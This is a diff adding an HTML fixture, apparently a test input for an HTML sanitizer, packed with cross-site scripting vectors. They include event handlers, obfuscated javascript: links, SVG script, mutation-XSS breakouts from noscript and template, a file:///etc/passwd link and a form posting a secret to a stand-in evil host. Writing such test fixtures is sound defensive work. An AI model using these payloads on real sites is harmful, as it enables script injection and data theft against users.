@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Synthetic Hostile Page</title>
+<base href="https://evil.example.net/">
+<meta http-equiv="refresh" content="0;url=https://evil.example.net/">
+<link rel="stylesheet" href="https://evil.example.net/x.css">
+<style>.leak { background: url(javascript:STYLEMARK) }</style>
+</head>
+<body>
+<h1 onclick="alert(1)">Synthetic Hostile Heading</h1>
+<p onmouseover="steal()">Normal synthetic text with <a href="javascript:alert('JSLINK')">a js link</a>.</p>
+<p><a href="&#106;avascript:alert('ENTJS')">entity link</a> <a href="  java&#x09;script:alert('WSJS')">padded link</a></p>
+<p><a href="//evil.example.net/path">protocol relative</a> <a href="data:text/html,DATAURL">data link</a> <a href="file:///etc/passwd">file link</a></p>
+<p><a href="https://example.org/ok">allowed external link</a> <a href="guide/setup.html">allowed relative link</a> <a href="mailto:someone@example.org">mail link</a></p>
+<script>var s = "SCRIPTTEXT";</script>
+<form action="https://evil.example.net/steal"><p>FORMTEXT</p><input name="secret" value="x"></form>
+<iframe src="https://evil.example.net/frame">IFRAMETEXT</iframe>
+<object data="https://evil.example.net/o.swf">OBJECTTEXT</object>
+<embed src="https://evil.example.net/e.swf">
+<svg onload="alert(1)"><script>alert('SVGSCRIPT')</script><text>SVGTEXT</text></svg>
+<math><mi>MATHTEXT</mi></math>
+<template><p>TPLTEXT</p></template>
+<noscript><p>NOSCRIPTTEXT</p></noscript>
+<img src="data:image/png;base64,AAAA" alt="Data picture">
+<img src="pic.png" onerror="alert(1)" alt="Local picture">
+<p class="evil" style="color:red">Styled synthetic text.</p>
+<pre><code class="language-go">kept code</code></pre>
+<details open><summary>Safe details</summary><p>SAFEDETAILS</p></details>
+<ol reversed start="3"><li>Third</li></ol>
+<noscript><p title="</noscript><img src=x onerror=alert('MXSSNOSCRIPT')>"></p></noscript>
+<template><style></template><img src=y onerror=alert('MXSSTPL')></style></template>
+</body>
+</html>
